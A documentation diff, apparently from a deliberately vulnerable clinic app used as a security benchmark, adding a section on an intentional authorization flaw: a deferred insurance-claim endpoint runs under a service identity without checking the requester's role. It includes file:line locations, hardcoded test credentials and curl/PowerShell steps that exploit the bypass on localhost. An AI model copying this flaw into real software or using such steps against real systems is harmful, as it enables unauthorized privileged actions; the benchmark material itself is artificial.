@@ -546,3 +546,50 @@ curl -s -o /dev/null -w "%{http_code}\n" $BASE/api/clinics/1/appointments/3 -H "
 - **receptionist** — schedule and manage appointments and patients for their clinic
 - **clinician** — review assigned appointments and write encounter notes
 - **clinic_admin** — manage staff and roles, configure clinics, approve overrides, run exports, and authorize billing
+
+## Deferred Insurance-Claim Submission via Internal Service Identity (asynchronous BFLA)
+
+Submitting an insurance claim for an appointment is a privileged billing action: only a `clinic_admin` of the appointment's clinic may do it. It is exposed through two paths that share one rule, `can_submit_claim(actor, appointment)` — a plain function that takes the actor explicitly (not the request), so it is reusable from a background thread, and decides on the **appointment's clinic**, not just on the claim object.
+
+- **Synchronous, correctly gated:** `POST /api/appointments/{id}/submit-claim` calls `can_submit_claim(request.user, appointment)` and returns `403` for a receptionist.
+- **Deferred, vulnerable:** `POST /api/appointments/{id}/request-claim-submission` only verifies the caller may act within the appointment's clinic, then dispatches an internal background task (`threading.Thread`) that mints a service-account token and submits the claim under the application's own service identity (`service-account`). The task **executes under the service identity without evaluating the originating actor's authorization** — it never calls `can_submit_claim` for the actor that requested the submission. The role check enforced on the synchronous path is bypassed on the deferred path.
+
+Authentication is always required (CWE-862, not CWE-306), and the receptionist requests submission for an appointment in their own clinic that they may already view (not IDOR/CWE-639). The missing control is the function-level role check on the deferred execution path.
+
+| Category | Operation | Source | Sink | Vulnerable here | File:line |
+|---|---|---|---|---|---|
+| BFLA (deferred / internal task, service identity) | Submit insurance claim for an appointment | `POST /api/appointments/{id}/request-claim-submission` (`scheduling/views.py:282`) dispatches `dispatch_claim_submission(...)` (`scheduling/views.py:297`) to a background thread (`services/internal_tasks.py:39`) | `InsuranceClaim.objects.create(...)` in `_run(...)` (`services/internal_tasks.py:29`) | the internal task runs under the `service-account` identity and never calls `can_submit_claim` for the requesting actor | `services/internal_tasks.py:29` |
+
+Contrast (gated, same rule): synchronous `POST /api/appointments/{id}/submit-claim` — `scheduling/views.py:264` (`can_submit_claim(request.user, appointment)`).
+
+### Verify
+
+`reception_a` is a receptionist and `admin_a` is a `clinic_admin`, both in the Riverside clinic. Use an appointment id in that clinic (the first one returned by `GET /api/appointments`).
+
+**Linux / macOS:**
+
+```bash
+B=http://localhost:8080
+RTOK=$(curl -s -X POST $B/api/token -H "Content-Type: application/json" -d '{"username":"reception_a","password":"Welcome@123"}' | python -c "import sys,json;print(json.load(sys.stdin)['token'])")
+APPT=$(curl -s $B/api/appointments -H "Authorization: Bearer $RTOK" | python -c "import sys,json;print(json.load(sys.stdin)[0]['id'])")
+# Synchronous gated path: receptionist denied
+curl -s -o /dev/null -w "%{http_code}\n" -X POST $B/api/appointments/$APPT/submit-claim -H "Authorization: Bearer $RTOK"               # 403
+# Deferred path: receptionist requests the same privileged submission
+curl -s -o /dev/null -w "%{http_code}\n" -X POST $B/api/appointments/$APPT/request-claim-submission -H "Authorization: Bearer $RTOK"   # 202
+sleep 2
+# The internal task created the claim under the service identity, with no actor authorization
+python -c "import sqlite3;print(list(sqlite3.connect('data/clinic.db').execute('SELECT appointment_id,status,submitted_by FROM scheduling_insuranceclaim')))"
+```
+
+**Windows (PowerShell):**
+
+```powershell
+$B="http://localhost:8080"
+$RTOK=(Invoke-RestMethod -Uri "$B/api/token" -Method POST -ContentType "application/json" -Body '{"username":"reception_a","password":"Welcome@123"}').token
+$h=@{ Authorization = "Bearer $RTOK" }
+$APPT=(Invoke-RestMethod -Uri "$B/api/appointments" -Headers $h)[0].id
+try { (Invoke-WebRequest -Uri "$B/api/appointments/$APPT/submit-claim" -Method POST -Headers $h -UseBasicParsing).StatusCode } catch { $_.Exception.Response.StatusCode.value__ }   # 403
+(Invoke-WebRequest -Uri "$B/api/appointments/$APPT/request-claim-submission" -Method POST -Headers $h -UseBasicParsing).StatusCode   # 202
+```
+
+**Expected:** the synchronous path returns `403` for the receptionist; the deferred path returns `202` and the background task creates an `InsuranceClaim` row with `submitted_by = service-account` — a privileged submission the receptionist could not perform directly, executed by the internal task without evaluating her authorization. In the safe project the task evaluates `can_submit_claim` on the originating actor and creates no claim when the actor is not a `clinic_admin` of that clinic.
